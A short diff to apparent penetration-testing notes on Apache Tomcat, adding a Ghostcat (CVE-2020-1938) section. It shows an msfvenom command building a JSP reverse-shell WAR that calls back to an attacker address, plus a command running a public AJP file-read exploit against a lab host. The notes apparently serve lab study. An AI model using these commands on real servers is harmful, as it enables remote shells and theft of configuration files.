@@ -75,3 +75,10 @@ or
 ```
 msfvenom -p java/jsp_shell_reverse_tcp LHOST=10.10.14.15 LPORT=4443 -f war > backup.war
 ```
+# CVE-2020-1938 : Ghostcat
+>All Tomcat versions before 9.0.31, 8.5.51, and 7.0.100 were found vulnerable
+```
+https://github.com/YDHCUI/CNVD-2020-10487-Tomcat-Ajp-lfi
+
+python2.7 tomcat-ajp.lfi.py app-dev.inlanefreight.local -p 8009 -f WEB-INF/web.xml
+```
